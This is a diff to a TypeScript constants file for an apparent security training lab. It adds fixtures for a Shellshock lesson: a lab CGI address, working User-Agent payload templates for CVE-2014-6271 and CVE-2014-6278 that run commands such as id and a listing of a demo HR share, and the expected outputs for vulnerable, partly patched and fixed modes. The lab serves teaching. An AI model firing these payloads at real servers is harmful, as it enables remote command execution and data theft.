@@ -65,3 +65,52 @@ export const JQUERY_CVES: Readonly<Record<Mode, readonly string[]>> = {
 
 /** The validator's refusal of the plain review. */
 export const JQUERY_REFUSED = "Reviews may use bold, italics and pictures only.";
+
+/** shellshock-cgi: the NAS status script's address on the intranet, as the attacker box reaches it. */
+export const SHELLSHOCK_CGI = (mode: Mode): string => `http://10.68.0.13:8080/v/shellshock-cgi/${mode}/cgi-bin/status.cgi`;
+
+/**
+ * shellshock-cgi: the `User-Agent` values the lesson sends with `curl -A`. Each prints a header and a blank line
+ * first, so the command's output is the answer's body.
+ */
+export const SHELLSHOCK_PAYLOADS = {
+  /**
+   * CVE-2014-6271: commands after a function definition in an environment variable (closed by patches 025 and 026).
+   * Absolute paths: Apache puts HTTP_USER_AGENT before PATH, so PATH is not set yet when Bash imports it (T1-C2).
+   */
+  classic: (command: string): string => `() { :; }; echo Content-Type: text/plain; echo; ${command}`,
+  /** CVE-2014-6278, lcamtuf's form: the function parser still ran it until patch 027 (the BASH_FUNC_ prefix). */
+  cve6278: (command: string): string => `() { _; } >_[$($())] { echo Content-Type: text/plain; echo; ${command}; }`,
+} as const;
+
+/** The commands the lesson runs through each payload. */
+export const SHELLSHOCK_COMMANDS = {
+  classic: { id: "/usr/bin/id", ls: "/usr/bin/ls -l /var/www/data/fjordstore/shares/hr" },
+  cve6278: { id: "id", ls: "ls -l /var/www/data/fjordstore/shares/hr" },
+} as const;
+
+/** What `id` prints for the intranet's Apache user: the start of a body a payload wrote. */
+export const SHELLSHOCK_ID = "uid=33(www-data) gid=33(www-data) groups=33(www-data)";
+
+/** The status script's own first line: the answer's first line when a payload did nothing. */
+export const SHELLSHOCK_STATUS = "Fjordstore NAS-2400 · status";
+
+/** Whether each payload runs a command, by mode (the Bash each mode's shebang names). */
+export const SHELLSHOCK_RUNS: Readonly<Record<Mode, { classic: boolean; cve6278: boolean }>> = {
+  vulnerable: { classic: true, cve6278: true },
+  naive: { classic: false, cve6278: true },
+  fixed: { classic: false, cve6278: false },
+};
+
+/** The Bash each mode runs, as the status line `Shell: GNU bash …` prints it (Fixed: the base image's 5.x, F4). */
+export const SHELLSHOCK_VERSIONS: Readonly<Record<Mode, string>> = { vulnerable: "4.3.0", naive: "4.3.26", fixed: "5." };
+
+/** The CVEs vulncheck lists for each mode's Bash (the snapshot's ranges). */
+export const SHELLSHOCK_CVES: Readonly<Record<Mode, readonly string[]>> = {
+  vulnerable: ["CVE-2014-6271", "CVE-2014-7169", "CVE-2014-6277", "CVE-2014-6278", "CVE-2014-7186", "CVE-2014-7187"],
+  naive: ["CVE-2014-6277", "CVE-2014-6278", "CVE-2014-7186", "CVE-2014-7187"],
+  fixed: [],
+};
+
+/** The HR share's files, which the `ls` lists (fake demo data in the image). */
+export const SHELLSHOCK_HR_FILES = ["payroll-2021-11.zip", "payroll-2021-12.zip", "staff-contracts-2021.zip"] as const;
